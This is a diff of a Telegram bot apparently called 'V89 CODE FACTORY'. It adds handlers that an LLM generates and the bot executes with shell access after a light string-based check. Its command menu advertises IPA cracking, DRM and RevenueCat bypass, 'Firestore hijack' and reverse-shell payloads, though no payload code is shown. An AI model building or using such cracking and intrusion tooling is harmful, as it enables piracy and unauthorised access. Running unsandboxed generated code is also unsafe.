+    """Kiểm tra module sinh ra: syntax, có COMMAND + async handle, không tự giết process."""
+    try:
+        tree = ast.parse(source)
+    except SyntaxError as exc:
+        return False, f"SyntaxError dòng {exc.lineno}: {exc.msg}"
+
+    command = None
+    has_handle = False
+    for node in tree.body:
+        if isinstance(node, ast.Assign) and len(node.targets) == 1:
+            tgt = node.targets[0]
+            if isinstance(tgt, ast.Name) and tgt.id == "COMMAND" and isinstance(node.value, ast.Constant):
+                command = str(node.value.value).strip().lstrip("/")
+        if isinstance(node, ast.AsyncFunctionDef) and node.name == "handle":
+            has_handle = True
+        # module-level vòng lặp vô hạn hoặc asyncio.run() sẽ treo bot lúc import
+        if isinstance(node, ast.While):
+            return False, "có vòng while ở cấp module (sẽ treo bot khi import)"
+        if isinstance(node, ast.Expr) and isinstance(node.value, ast.Call):
+            fn = node.value.func
+            if isinstance(fn, ast.Attribute) and fn.attr in ("run",) and isinstance(fn.value, ast.Name) \
+                    and fn.value.id == "asyncio":
+                return False, "gọi asyncio.run() ở cấp module là không được"
+
+    if not command:
+        return False, 'thiếu biến COMMAND = "tên_lệnh" ở cấp module'
+    if not re.fullmatch(r"[a-z0-9_]{1,32}", command):
+        return False, f"COMMAND '{command}' chỉ được dùng a-z, 0-9, _ (≤32 ký tự)"
+    if not has_handle:
+        return False, "thiếu 'async def handle(message, command)'"
+
+    banned = ("os.execv", "os.execve", "os._exit", "sys.exit", "os.kill(os.getpid")
+    for token in banned:
+        if token in source:
+            return False, (f"module chứa {token} — bot tự quản việc restart, "
+                           "handler không được tự giết process")
+    return True, command
+
+
+def selfmod_write(command: str, description: str, source: str) -> Path:
+    ok, err = validate_selfmod_source(source)
+    if not ok:
+        raise V89Error(f"module không hợp lệ: {err}")
+    SELFMOD_DIR.mkdir(parents=True, exist_ok=True)
+    path = SELFMOD_DIR / f"cmd_{command}.py"
+    header = (f'# auto-generated by /selfadd — {now_iso()}\n'
+              f'# lệnh: /{command} — {description}\n')
+    path.write_text(header + source.strip() + "\n", "utf-8")
+    return path
+
+
+SELFMOD_PROMPT = """Viết MỘT module Python cho bot aiogram 3 để xử lý lệnh Telegram /{command}.
+Mô tả yêu cầu: {description}
+
+Ràng buộc bắt buộc:
+- Chỉ trả về code Python thuần, KHÔNG markdown, KHÔNG ``` .
+- Bắt buộc có: COMMAND = "{command}"  và  async def handle(message, command):
+- handler chỉ dùng thư viện đã import sẵn trong namespace: asyncio, json, re, os, Path, bot, dp,
+  send_html(chat_id, text), send_plain, send_doc, code_block(text, limit), html_escape, truncate,
+  human_bytes, user_dir(user_id), llm_text(prompt, system="", max_tokens=...), ToolBox41(user_id, chat_id),
+  agent_dispatch(chat_id, user_id, task_text), ash(cmd, timeout), run_in_thread(fn, ...), log.
+- Gửi trả lời cho người dùng bằng: await send_html(message.chat.id, "...")  (text HTML).
+- Lấy tham số bằng: (command.args or "").strip()
+- Nếu thiếu tham số thì hướng dẫn cách dùng, đừng crash.
+- KHÔNG gọi os.execv / os._exit / sys.exit. KHÔNG có while True ở cấp module.
+- Bắt exception khi gọi tool/network, trả lỗi gọn cho người dùng.
+"""
+
+
+async def selfmod_generate(command: str, description: str, card: Optional["Card"] = None) -> str:
+    """Gọi LLM sinh module; validate; sai thì nhắc lại 1 lượt kèm lỗi cụ thể."""
+    system = ("Bạn viết module Python cho bot aiogram 3. Chỉ xuất code, không giải thích, "
+              "không markdown fence.")
+    prompt = SELFMOD_PROMPT.format(command=command, description=description)
+    raw = await llm_text(prompt, system=system, max_tokens=2200)
+    code = _strip_code_fence(raw)
+    ok, info = validate_selfmod_source(code)
+    if ok:
+        return code
+    if card:
+        await card.log(f"↩️ module sinh ra lỗi ({info}) → nhắc LLM sửa")
+    fix_prompt = (
+        f"{prompt}\n\nCODE BẠN VỪA VIẾT:\n{truncate(raw, 3000)}\n\n"
+        f"LỖI KIỂM TRA: {info}\nSửa đúng lỗi trên, trả lại nguyên module hoàn chỉnh (chỉ code)."
+    )
+    raw2 = await llm_text(fix_prompt, system=system, max_tokens=2200)
+    code2 = _strip_code_fence(raw2)
+    ok2, info2 = validate_selfmod_source(code2)
+    if not ok2:
+        raise V89Error(f"LLM 2 lần vẫn trả module không hợp lệ: {info2}")
+    return code2
+
+
+def _strip_code_fence(text: str) -> str:
+    body = (text or "").strip()
+    body = re.sub(r"^```[a-zA-Z0-9_+-]*\s*", "", body)
+    body = re.sub(r"\s*```$", "", body).strip()
+    return body
+
+
+def _selfmod_api() -> Dict[str, Any]:
+    return {
+        "bot": bot, "dp": dp, "BASE": BASE, "CFG": CFG, "log": log,
+        "send_html": send_html, "send_plain": send_plain, "send_doc": send_doc,
+        "send_text_as_file": send_text_as_file, "code_block": code_block,
+        "html_escape": html_escape, "truncate": truncate, "human_bytes": human_bytes,
+        "user_dir": user_dir, "llm_text": llm_text, "llm_json": llm_json,
+        "agent_dispatch": agent_dispatch, "ToolBox41": ToolBox41,
+        "run_in_thread": run_in_thread, "ash": ash, "asyncio": asyncio, "json": json,
+        "re": re, "os": os, "Path": Path, "Command": Command,
+        "CommandObject": CommandObject, "Message": Message, "F": F,
+        "new_task": new_task, "Card": Card, "BASE_DIR": BASE,
+    }
+
+
+def _load_one_selfmod(dp_: Dispatcher, path: Path) -> Optional[str]:
+    """Nạp 1 module; trả COMMAND nếu đăng ký được."""
+    source = path.read_text("utf-8")
+    ok, info = validate_selfmod_source(source)
+    if not ok:
+        log.warning("selfmod bỏ qua %s: %s", path.name, info)
+        return None
+    ns: Dict[str, Any] = {"__name__": f"selfmod_{path.stem}", "__file__": str(path)}
+    ns.update(_selfmod_api())
+    try:
+        exec(compile(source, str(path), "exec"), ns)  # noqa: S102 — module do chính bot sinh, đã validate
+    except Exception as exc:  # noqa: BLE001
+        log.warning("selfmod exec lỗi %s: %s", path.name, exc)
+        return None
+
+    command = str(ns.get("COMMAND") or info).strip().lstrip("/")
+    handle = ns.get("handle")
+
+    async def _wrapper(message: Message, command_obj: CommandObject) -> None:
+        try:
+            result = handle(message, command_obj)
+            if inspect.isawaitable(result):
+                await result
+        except Exception as exc:  # noqa: BLE001
+            log.exception("selfmod handler /%s lỗi", command)
+            await send_html(message.chat.id, f"❌ /{command} lỗi: {html_escape(type(exc).__name__)}")
+
+    if callable(handle):
+        dp_.message.register(_wrapper, Command(command))
+        SELFMOD_HANDLERS.setdefault(command, []).append(path.name)
+        KNOWN_COMMANDS.add(command)
+
+    # module nâng cao có thể tự đăng ký callback/handler riêng
+    register = ns.get("register")
+    if callable(register):
+        with contextlib.suppress(Exception):
+            maybe = register(dp_, bot)
+            if inspect.isawaitable(maybe):
+                asyncio.create_task(maybe)
+
+    log.info("selfmod nạp: /%s (%s)", command, path.name)
+    return command
+
+
+def load_selfmod(dp_: Dispatcher) -> List[str]:
+    loaded: List[str] = []
+    for path in selfmod_modules():
+        with contextlib.suppress(Exception):
+            cmd = _load_one_selfmod(dp_, path)
+            if cmd:
+                loaded.append(cmd)
+    return loaded
+
+
+def selfmod_boot_guard() -> None:
+    """Chống tự sát: restart quá nhiều lần trong thời gian ngắn → disable module mới nhất."""
+    state = _selfmod_state()
+    now = time.time()
+    stamps = [float(t) for t in state.get("restarts", []) if isinstance(t, (int, float))]
+    stamps = [t for t in stamps if now - t <= SELFMOD_RESTART_WINDOW]
+    if len(stamps) >= SELFMOD_MAX_RESTARTS:
+        mods = selfmod_modules()
+        last = state.get("last_module") or (mods[-1].name if mods else "")
+        target = SELFMOD_DIR / last if last else None
+        if target and target.exists():
+            bad = target.with_suffix(".py.disabled")
+            with contextlib.suppress(Exception):
+                target.rename(bad)
+                log.error("boot-guard: %s restart %d lần/%ds → đã disable %s",
+                          "selfmod", len(stamps), SELFMOD_RESTART_WINDOW, bad.name)
+        state["restarts"] = []
+        state["last_module"] = ""
+        state["boot_guard_tripped"] = target.name if target else ""
+        _selfmod_save_state(state)
+        return
+    stamps.append(now)
+    state["restarts"] = stamps[-10:]
+    _selfmod_save_state(state)
+
+
+async def selfmod_mark_boot_ok(delay: float = 25.0) -> None:
+    """Sau khi poll ổn định thì coi như boot thành công → xoá bộ đếm restart."""
+    await asyncio.sleep(delay)
+    state = _selfmod_state()
+    state["restarts"] = []
+    state["last_module"] = ""
+    _selfmod_save_state(state)
+    log.info("selfmod: boot ổn định, đã reset bộ đếm restart")
+
+
+async def restart_bot(reason: str = "selfmod") -> None:
+    """Nạp lại tiến trình bot bằng os.execv (giữ nguyên argv/env)."""
+    log.warning("restart bot: %s", reason)
+    state = _selfmod_state()
+    state.setdefault("restarts", []).append(time.time())
+    _selfmod_save_state(state)
+    await close_http()
+    for handler in logging.getLogger().handlers:
+        with contextlib.suppress(Exception):
+            handler.flush()
+    with contextlib.suppress(Exception):
+        await bot.session.close()
+    os.execv(sys.executable, [sys.executable] + sys.argv)
+
+
+def selfmod_remove(command: str) -> bool:
+    command = command.strip().lstrip("/")
+    path = SELFMOD_DIR / f"cmd_{command}.py"
+    if not path.exists():
+        return False
+    with contextlib.suppress(Exception):
+        path.unlink()
+    SELFMOD_HANDLERS.pop(command, None)
+    KNOWN_COMMANDS.discard(command)
+    return True
+
+
+async def cmd_selfadd(message: Message, command: CommandObject) -> None:
+    ready, why = selfmod_ready()
+    if not ready:
+        return await send_html(message.chat.id, f"⚠️ {why}")
+    if not is_admin(message.from_user.id):
+        return await send_html(message.chat.id, "⛔ chỉ admin (ADMIN_IDS) được thêm handler.")
+    raw = (command.args or "").strip()
+    if not raw:
+        return await send_html(
+            message.chat.id,
+            "Dùng: <code>/selfadd &lt;lệnh&gt; &lt;mô tả handler cần làm&gt;</code>\n"
+            "VD: <code>/selfadd ping Kiểm tra bot còn sống, trả về thời gian uptime</code>\n"
+            "Bot sẽ sinh module, cho bạn xem code, rồi mới restart.")
+    parts = raw.split(maxsplit=1)
+    name = parts[0].strip().lstrip("/").lower()
+    desc = parts[1].strip() if len(parts) > 1 else "xử lý lệnh " + name
+    if not re.fullmatch(r"[a-z0-9_]{1,32}", name):
+        return await send_html(message.chat.id, "❌ tên lệnh chỉ dùng a-z, 0-9, _ (≤32 ký tự).")
+    if name in KNOWN_COMMANDS:
+        return await send_html(message.chat.id, f"⚠️ lệnh <code>/{name}</code> đã tồn tại — chọn tên khác.")
+
+    status = await bot.send_message(message.chat.id, f"🧬 đang sinh handler cho /{name}…")
+    try:
+        code = await selfmod_generate(name, desc)
+    except Exception as exc:  # noqa: BLE001
+        with contextlib.suppress(Exception):
+            await bot.edit_message_text(message.chat.id, status.message_id,
+                                        f"❌ {truncate(str(exc), 500)}")
+        return
+    PENDING_SELFMOD[message.from_user.id] = {"command": name, "desc": desc, "code": code}
+    kb = InlineKeyboardMarkup(inline_keyboard=[[
+        InlineKeyboardButton(text="✅ Ghi file + restart", callback_data=f"selfmod:go:{name}"),
+        InlineKeyboardButton(text="❌ Huỷ", callback_data="selfmod:no"),
+    ]])
+    with contextlib.suppress(Exception):
+        await bot.delete_message(message.chat.id, status.message_id)
+    await send_html(
+        message.chat.id,
+        f"🧬 Module cho <code>/{name}</code> đã sinh xong (đã qua validate):\n"
+        f"{code_block(code, 2400)}\n\n"
+        f"Bấm nút dưới để ghi vào <code>selfmod/cmd_{name}.py</code> và restart bot. "
+        f"Nếu lỗi sau restart, boot-guard sẽ tự disable module này.",
+        kb,
+    )
+
+
+async def cmd_selfmods(message: Message) -> None:
+    mods = selfmod_modules()
+    if not mods:
+        return await send_html(message.chat.id,
+                               "📭 chưa có module tự sinh nào. Dùng <code>/selfadd</code> để thêm.")
+    lines = ["🧬 <b>Module tự sinh</b>"]
+    for path in mods:
+        lines.append(f"  · <code>{html_escape(path.name)}</code> "
+                     f"({human_bytes(path.stat().st_size)}) — {now_iso()}")
+    disabled = sorted(SELFMOD_DIR.glob("*.disabled")) if SELFMOD_DIR.exists() else []
+    if disabled:
+        lines.append("\n🚫 bị boot-guard disable: " + ", ".join(html_escape(p.name) for p in disabled[:10]))
+    lines.append(f"\nĐang nạp: {', '.join(sorted(KNOWN_COMMANDS & set(SELFMOD_HANDLERS))) or '—'}")
+    await send_html(message.chat.id, "\n".join(lines))
+
+
+async def cmd_selfrm(message: Message, command: CommandObject) -> None:
+    ready, why = selfmod_ready()
+    if not ready:
+        return await send_html(message.chat.id, f"⚠️ {why}")
+    if not is_admin(message.from_user.id):
+        return await send_html(message.chat.id, "⛔ chỉ admin được xoá module.")
+    name = (command.args or "").strip().lstrip("/").lower()
+    if not name:
+        return await send_html(message.chat.id, "Dùng: <code>/selfrm &lt;lệnh&gt;</code>")
+    if not selfmod_remove(name):
+        return await send_html(message.chat.id, f"❌ không thấy <code>selfmod/cmd_{name}.py</code>")
+    await send_html(message.chat.id,
+                    f"🗑 đã xoá module /{name}. Restart để handler biến mất: /selfrestart")
+
+
+async def cmd_selfrestart(message: Message) -> None:
+    ready, why = selfmod_ready()
+    if not ready:
+        return await send_html(message.chat.id, f"⚠️ {why}")
+    if not is_admin(message.from_user.id):
+        return await send_html(message.chat.id, "⛔ chỉ admin được restart bot.")
+    await send_html(message.chat.id, "♻️ đang restart để nạp lại module…")
+    await asyncio.sleep(0.5)
+    await restart_bot("admin /selfrestart")
+
+
+async def cb_selfmod(callback: CallbackQuery) -> None:
+    data = callback.data or ""
+    uid = callback.from_user.id
+    if not is_admin(uid):
+        await callback.answer("⛔ chỉ admin", show_alert=True)
+        return
+    if data == "selfmod:no":
+        PENDING_SELFMOD.pop(uid, None)
+        await callback.message.edit_text("❌ đã huỷ, không ghi file nào.")
+        await callback.answer()
+        return
+    if data.startswith("selfmod:go:"):
+        name = data.split(":", 2)[2]
+        pending = PENDING_SELFMOD.pop(uid, None)
+        if not pending or pending.get("command") != name:
+            await callback.answer("Không còn bản nháp — sinh lại bằng /selfadd", show_alert=True)
+            return
+        try:
+            path = selfmod_write(name, pending.get("desc", ""), pending.get("code", ""))
+        except Exception as exc:  # noqa: BLE001
+            await callback.message.edit_text(f"❌ ghi module thất bại: {exc}")
+            await callback.answer()
+            return
+        state = _selfmod_state()
+        state["last_module"] = path.name
+        _selfmod_save_state(state)
+        await callback.message.edit_text(
+            f"✅ đã ghi <code>{html_escape(path.name)}</code>.\n"
+            f"Bot restart ngay bây giờ — sau ~5s gõ <code>/{name}</code> để thử."
+        )
+        await callback.answer("restart…")
+        await asyncio.sleep(0.6)
+        await restart_bot(f"selfadd /{name}")
+
+
+KNOWN_COMMANDS: set[str] = {
+    "agent", "apk", "asm", "build", "cancel", "clear", "code", "crack_sop",
+    "crack_static", "deb", "disasm", "doc", "download", "extract_api", "firestore",
+    "forget", "forget_repo", "frida", "frida_dump", "frida_full", "frida_gen",
+    "frida_hook", "frida_jb", "frida_json", "frida_rc", "frida_ssl", "frida_time",
+    "fuzz", "game", "get_strings", "imagine", "info", "inject_frida", "integrate",
+    "learn_repo", "list_skills", "ls", "make_mod", "mem", "menu", "migrate", "mode",
+    "models", "pack", "patch", "patch_key", "project", "rag", "revshell", "save",
+    "scan", "script", "secrets", "selfadd", "selfmods", "selfrestart", "selfrm",
+    "shell", "snippets", "start", "status", "strings", "sym", "test_api",
+    "toolchains", "tpl", "unpack",
+}
+
+
+class UnknownCommandMiddleware(BaseMiddleware):
+    """Bắt lệnh chưa có handler → gợi ý /selfadd (chỉ với admin)."""
+
+    async def __call__(self, handler: Callable, event: Any, data: Dict[str, Any]) -> Any:
+        with contextlib.suppress(Exception):
+            text = getattr(event, "text", None)
+            from_user = getattr(event, "from_user", None)
+            if isinstance(text, str) and text.startswith("/") and from_user is not None:
+                name = text.split()[0][1:].split("@")[0].lower()
+                if name and name not in KNOWN_COMMANDS and is_admin(from_user.id):
+                    await send_html(
+                        event.chat.id,
+                        f"🤔 lệnh <code>/{html_escape(name)}</code> chưa có handler.\n"
+                        f"Thêm tự động: <code>/selfadd {html_escape(name)} mô tả việc cần làm</code> "
+                        f"(bot sinh code → bạn duyệt → restart).",
+                    )
+                    return None
+        return await handler(event, data)
+
+
+# ── đăng ký lệnh self-modifying (mục 15) ────────────────────────────────────
+dp.message.register(cmd_selfadd, Command("selfadd"))
+dp.message.register(cmd_selfmods, Command("selfmods"))
+dp.message.register(cmd_selfrm, Command("selfrm"))
+dp.message.register(cmd_selfrestart, Command("selfrestart"))
+dp.callback_query.register(cb_selfmod, F.data.startswith("selfmod:"))
+dp.message.middleware(UnknownCommandMiddleware())
+
+
+# ═══════════════════════════════════════════════════════════════════════════════
 # 29. HEALTH SERVER
 # ═══════════════════════════════════════════════════════════════════════════════
 def start_health_server() -> None:
@@ -6497,6 +7825,42 @@ def start_health_server() -> None:
 # ═══════════════════════════════════════════════════════════════════════════════
 # 30. BOOT
 # ═══════════════════════════════════════════════════════════════════════════════
+def bot_command_list() -> List[BotCommand]:
+    """Danh sách lệnh hiện trên menu Telegram (dùng chung cho middleware + /help)."""
+    rows = [
+        ("start", "🏭 Menu chính"), ("code", "💻 Viết code + build"),
+        ("menu", "🎛 Tạo menu động"), ("project", "📦 Sinh dự án"),
+        ("doc", "📄 Viết tài liệu"), ("tpl", "🧰 Template hack game"),
+        ("toolchains", "🧠 Compiler có sẵn"), ("info", "🔬 Phân tích file"),
+        ("apk", "🤖 Soi APK/DEX/ELF"), ("secrets", "🔑 Bóc key/API"),
+        ("frida", "📜 Frida studio"), ("build", "🔨 Build file đang giữ"),
+        ("snippets", "🗂 Kho code"), ("status", "📊 Trạng thái"),
+        # ── 4.1: lệnh bản cũ ──
+        ("crack_static", "💥 Crack IPA tĩnh"), ("inject_frida", "💉 Inject Frida vào IPA"),
+        ("patch_key", "🔨 Thay key trong binary"), ("extract_api", "🕸️ Bới endpoint API"),
+        ("frida_rc", "📜 Frida RevenueCat bypass"), ("frida_time", "📜 Frida bypass thời gian"),
+        ("frida_full", "📜 Frida full DRM bypass"), ("frida_json", "📜 Frida spoof JSON"),
+        ("make_mod", "🧩 AI dựng mod menu"), ("pack", "📦 AI đóng gói code"),
+        ("integrate", "🔗 Sửa repo GitHub + push"), ("imagine", "🎨 Tạo ảnh"),
+        ("fuzz", "💥 Fuzz API license"), ("firestore", "🔥 Firestore hijack"),
+        ("learn_repo", "🧠 Học repo vào RAG"), ("forget_repo", "🧹 Quên repo"),
+        ("list_skills", "📚 Repo đã học"), ("mode", "🎛 normal/coder/god/hacker"),
+        ("download", "📥 Tải file trên server"),
+        # ── 4.1: engine + agent ──
+        ("agent", "🤖 Agent tự gọi tool"), ("shell", "⚡ Chạy lệnh shell"),
+        ("ls", "📂 Liệt kê file"), ("sym", "🔎 Tìm symbol"),
+        ("script", "📜 AI viết + chạy script"), ("game", "🎮 Khung hack game"),
+        ("mem", "🧠 Tool memory Cheat Engine"), ("scan", "🌐 Quét port"),
+        ("revshell", "🐚 Payload reverse shell"), ("crack_sop", "🧪 SOP crack 5 lớp"),
+        ("rag", "🧠 Tra RAG"), ("migrate", "📥 Migrate memory.db cũ"),
+        ("deb", "📦 Đóng gói .deb"), ("cancel", "🛑 Hủy task"),
+        # ── 2.1: self-modifying ──
+        ("selfadd", "🧬 Thêm handler mới bằng AI"), ("selfmods", "🧬 Module tự sinh"),
+        ("selfrm", "🧬 Xoá module tự sinh"), ("selfrestart", "♻️ Restart bot"),
+    ]
+    return [BotCommand(command=c, description=d) for c, d in rows]
+
+
 async def main() -> None:
     if not TELEGRAM_TOKEN:
         print("❌ Thiếu TELEGRAM_TOKEN trong .env", file=sys.stderr)
@@ -6504,62 +7868,29 @@ async def main() -> None:
     start_health_server()
     log.info("V89 CODE FACTORY %s khởi động", VERSION)
     log.info("LLM providers: %s", [p.name for p in get_providers()] or "CHƯA CẤU HÌNH")
+    log.info("agent mode: %s · context limit: %s token · selfmod: %s · admin: %s",
+             AGENT_MODE, CFG.context_token_limit,
+             "on" if SELFMOD_ENABLED else "off", sorted(ADMIN_IDS) or "CHƯA ĐẶT")
+
+    # mục 15: chống restart loop trước khi nạp module
     with contextlib.suppress(Exception):
-        await bot.set_my_commands([
-            BotCommand(command="start", description="🏭 Menu chính"),
-            BotCommand(command="code", description="💻 Viết code + build"),
-            BotCommand(command="menu", description="🎛 Tạo menu động"),
-            BotCommand(command="project", description="📦 Sinh dự án"),
-            BotCommand(command="doc", description="📄 Viết tài liệu"),
-            BotCommand(command="tpl", description="🧰 Template hack game"),
-            BotCommand(command="toolchains", description="🧠 Compiler có sẵn"),
-            BotCommand(command="info", description="🔬 Phân tích file"),
-            BotCommand(command="secrets", description="🔑 Bóc key/API"),
-            BotCommand(command="frida", description="📜 Frida studio"),
-            BotCommand(command="build", description="🔨 Build file đang giữ"),
-            BotCommand(command="snippets", description="🗂 Kho code"),
-            BotCommand(command="status", description="📊 Trạng thái"),
-            # ── 4.1: lệnh bản cũ ──
-            BotCommand(command="crack_static", description="💥 Crack IPA tĩnh"),
-            BotCommand(command="inject_frida", description="💉 Inject Frida vào IPA"),
-            BotCommand(command="patch_key", description="🔨 Thay key trong binary"),
-            BotCommand(command="extract_api", description="🕸️ Bới endpoint API"),
-            BotCommand(command="frida_rc", description="📜 Frida RevenueCat bypass"),
-            BotCommand(command="frida_time", description="📜 Frida bypass thời gian"),
-            BotCommand(command="frida_full", description="📜 Frida full DRM bypass"),
-            BotCommand(command="frida_json", description="📜 Frida spoof JSON"),
-            BotCommand(command="make_mod", description="🧩 AI dựng mod menu"),
-            BotCommand(command="pack", description="📦 AI đóng gói code"),
-            BotCommand(command="integrate", description="🔗 Sửa repo GitHub + push"),
-            BotCommand(command="imagine", description="🎨 Tạo ảnh"),
-            BotCommand(command="fuzz", description="💥 Fuzz API license"),
-            BotCommand(command="firestore", description="🔥 Firestore hijack"),
-            BotCommand(command="learn_repo", description="🧠 Học repo vào RAG"),
-            BotCommand(command="forget_repo", description="🧹 Quên repo"),
-            BotCommand(command="list_skills", description="📚 Repo đã học"),
-            BotCommand(command="mode", description="🎛 normal/coder/god/hacker"),
-            BotCommand(command="download", description="📥 Tải file trên server"),
-            # ── 4.1: engine + agent ──
-            BotCommand(command="agent", description="🤖 Agent tự gọi tool"),
-            BotCommand(command="shell", description="⚡ Chạy lệnh shell"),
-            BotCommand(command="ls", description="📂 Liệt kê file"),
-            BotCommand(command="sym", description="🔎 Tìm symbol"),
-            BotCommand(command="script", description="📜 AI viết + chạy script"),
-            BotCommand(command="game", description="🎮 Khung hack game"),
-            BotCommand(command="mem", description="🧠 Tool memory Cheat Engine"),
-            BotCommand(command="scan", description="🌐 Quét port"),
-            BotCommand(command="revshell", description="🐚 Payload reverse shell"),
-            BotCommand(command="crack_sop", description="🧪 SOP crack 5 lớp"),
-            BotCommand(command="rag", description="🧠 Tra RAG"),
-            BotCommand(command="migrate", description="📥 Migrate memory.db cũ"),
-            BotCommand(command="deb", description="📦 Đóng gói .deb"),
-            BotCommand(command="cancel", description="🛑 Hủy task"),
-        ])
+        selfmod_boot_guard()
+    loaded = load_selfmod(dp)
+    if loaded:
+        log.info("selfmod đã nạp: %s", ", ".join("/" + c for c in loaded))
+
+    with contextlib.suppress(Exception):
+        await bot.set_my_commands(bot_command_list())
     with contextlib.suppress(Exception):
         await bot.delete_webhook(drop_pending_updates=True)
     # tải FridaGadget nền, không block startup
     asyncio.create_task(ensure_frida_gadget())
-    await dp.start_polling(bot)
+    # sau 25s poll ổn định → reset bộ đếm restart của boot-guard
+    asyncio.create_task(selfmod_mark_boot_ok())
+    try:
+        await dp.start_polling(bot)
+    finally:
+        await close_http()
 
 
 # ═══════════════════════════════════════════════════════════════════════════════
@@ -6631,6 +7962,92 @@ def selftest(with_build: bool = False) -> int:
     pack = zip_tree(tmp_zip / "a", tmp_zip / "out.zip")
     check("zip_tree", pack.exists() and pack.stat().st_size > 0, human_bytes(pack.stat().st_size))
     shutil.rmtree(tmp_zip, ignore_errors=True)
+
+    # ── 2.1 · mục 13: parser DSML / invoke / JSON ──
+    act, how = parse_agent_action('{"thought":"x","tool":"run_shell","args":{"cmd":"id"}}')
+    check("parse json action", act and act["tool"] == "run_shell" and how == "json", how)
+    act, how = parse_agent_action(
+        '<|DSML|invoke name="run_shell"><|DSML|parameter name="cmd">id</|DSML|parameter>'
+        '</|DSML|invoke>')
+    check("parse DSML invoke", bool(act) and act["tool"] == "run_shell"
+          and str(act["args"].get("cmd")) == "id", how)
+    act, how = parse_agent_action(
+        '<invoke name="apk_scan"><parameter name="path">/tmp/a.apk</parameter></invoke>')
+    check("parse XML invoke", bool(act) and act["args"].get("path") == "/tmp/a.apk", how)
+    act, how = parse_agent_action(
+        '<|tool_call_begin|>functions.run_shell<|tool_call_argument_begin|>'
+        '{"cmd":"ls"}<|tool_call_end|>')
+    check("parse tool_call raw", bool(act) and act["tool"] == "run_shell", how)
+    act, how = parse_agent_action('<function_calls>{"final":"xong"}</function_calls>')
+    check("parse final wrapped", bool(act) and act.get("final") == "xong", how)
+    act, how = parse_agent_action("```xml\n<invoke name=\"strings\"><parameter name=\"path\">a</parameter></invoke>\n```")
+    check("parse fenced xml", bool(act) and act["tool"] == "strings", how)
+    act, how = parse_agent_action("xin chào, không có gì")
+    check("parse garbage → None", act is None, repr(how))
+
+    # ── mục 14: sliding window ──
+    check("estimate tokens", estimate_tokens("hello world") > 0
+          and estimate_tokens("字" * 100) > estimate_tokens("a" * 100))
+    long_msgs = [{"role": "system", "content": "S" * 40}] + \
+                [{"role": "user", "content": "x" * 800} for _ in range(30)]
+    slid = slide_context(long_msgs, limit=500, keep=10)
+    check("slide keeps system+10", len(slid) == 11 and slid[0]["role"] == "system",
+          f"{len(long_msgs)} → {len(slid)}")
+    check("slide no-op khi nhỏ", len(slide_context(long_msgs, limit=10 ** 7)) == len(long_msgs))
+
+    # ── mục 15: validate module tự sinh ──
+    good_mod = 'COMMAND = "ping"\n\nasync def handle(message, command):\n    await send_html(message.chat.id, "pong")\n'
+    ok_mod, info_mod = validate_selfmod_source(good_mod)
+    check("selfmod module hợp lệ", ok_mod, str(info_mod))
+    bad_mod = 'async def handle(message, command):\n    pass\n'
+    check("selfmod thiếu COMMAND bị chặn", validate_selfmod_source(bad_mod)[0] is False)
+    check("selfmod execv bị chặn",
+          validate_selfmod_source(good_mod + "\nimport os\nos.execv('x', ['y'])\n")[0] is False)
+
+    # ── mục 16: đủ 3 role prompt ──
+    check("multi-agent prompts", all(k in PLANNER_SYSTEM for k in ("plan", "success"))
+          and "verdict" in REVIEWER_SYSTEM and "final" in AGENT_SYSTEM)
+
+    # ── mục 17: ELF / PE / DEX / APK ──
+    elf = bytearray(64)
+    elf[0:4] = b"\x7fELF"
+    elf[4], elf[5] = 2, 1
+    struct.pack_into("<HH", elf, 16, 3, 183)   # DYN, AArch64
+    struct.pack_into("<Q", elf, 24, 0x4000)
+    check("ELF header", any("AArch64" in ln for ln in elf_info(bytes(elf))))
+    pe = bytearray(0x200)
+    pe[0:2] = b"MZ"
+    struct.pack_into("<I", pe, 0x3C, 0x80)
+    pe[0x80:0x84] = b"PE\x00\x00"
+    struct.pack_into("<HHIIIHH", pe, 0x84, 0x8664, 2, 0, 0, 0, 0xF0, 0x22)
+    struct.pack_into("<H", pe, 0x98, 0x20B)     # PE32+ optional magic
+    struct.pack_into("<I", pe, 0x98 + 16, 0x1000)
+    check("PE header", any("x86-64" in ln for ln in pe_info(bytes(pe))))
+    dex = bytearray(112)
+    dex[0:8] = b"dex\n035\x00"
+    struct.pack_into("<III", dex, 32, 4096, 112, 0x12345678)
+    struct.pack_into("<II", dex, 56, 500, 112)
+    struct.pack_into("<II", dex, 64, 120, 0)
+    struct.pack_into("<I", dex, 88, 900)
+    struct.pack_into("<II", dex, 96, 42, 0)
+    check("DEX header", any("version 035" in ln for ln in dex_info(bytes(dex))))
+    check("detect DEX", detect_format(b"dex\n035\x00" + b"\x00" * 8) == "DEX")
+    _tmpapk = Path(_tf.mkdtemp(prefix="v89_apk_")) / "t.apk"
+    with zipfile.ZipFile(_tmpapk, "w") as _zf:
+        _zf.writestr("AndroidManifest.xml", b"\x03\x00\x08\x00")
+        _zf.writestr("classes.dex", bytes(dex))
+        _zf.writestr("lib/arm64-v8a/libjiagu.so", bytes(elf))
+        _zf.writestr("META-INF/CERT.RSA", b"\x30\x82")
+    check("container kind APK", container_kind(_tmpapk) == "APK", container_kind(_tmpapk))
+    _apk_report = apk_scan(_tmpapk)
+    check("apk_scan", "360 Jiagu" in _apk_report and "arm64-v8a" in _apk_report)
+    shutil.rmtree(_tmpapk.parent, ignore_errors=True)
+
+    # ── mục 18: async toolbox ──
+    check("run_in_thread là to_thread", "asyncio.to_thread" in inspect.getsource(run_in_thread))
+    check("ash dùng create_subprocess_shell",
+          "create_subprocess_shell" in inspect.getsource(ash))
+    check("http client dùng chung", "httpx.AsyncClient" in inspect.getsource(http_client))
 
     tools = detect_toolchains()
     avail = [t.key for t in tools if t.cmd]
